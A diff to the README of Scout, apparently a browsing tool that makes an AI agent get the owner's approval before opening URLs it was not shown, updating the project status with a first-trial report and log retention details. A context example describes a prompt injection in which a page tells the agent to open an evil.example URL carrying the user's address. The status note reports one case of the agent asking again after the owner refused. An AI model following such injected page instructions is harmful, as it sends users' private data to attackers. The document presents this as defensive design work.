@@ -20,7 +20,7 @@ For example, you ask your Agent to compare two kettles:
 1. It calls Scout's `search`, and opens the results with `read` and `product`. You aren't asked, because Scout showed it those URLs.
 2. A page tells it to open `https://evil.example/?q=<your address>`. Scout never showed it that URL, so you get a message on your phone with the full URL. You tap **Deny**, and nothing is sent.
 
-**Status: work in progress.** The tools below work, but Scout hasn't been through a full trial with a real Agent yet, so don't give it to one that holds anything private. [PLAN.md](PLAN.md) has the design, the decisions behind it and the build order.
+**Status: work in progress.** In its first trial, on 23 December 2026, a real Agent used Scout to answer ten everyday questions, and nine went well. In the tenth, it asked again after the Owner said no; Scout still opened nothing. That's one Owner and one evening, so think carefully before giving Scout to an Agent that holds anything private. [PLAN.md](PLAN.md) has the design, the decisions behind it and the build order.
 
 ## Contents
 
@@ -118,7 +118,7 @@ docker compose up -d --build
 docker compose logs -f
 ```
 
-Scout logs the full URL of every request its browser makes, so treat the log as private.
+Scout logs the full URL of every request its browser makes, so treat the log as private. `compose.yaml` keeps the newest 30 MB, and recreating the container deletes it.
 
 "Always allow this site" means that site may be sent anything the Agent knows. To list those sites, or remove one:
 
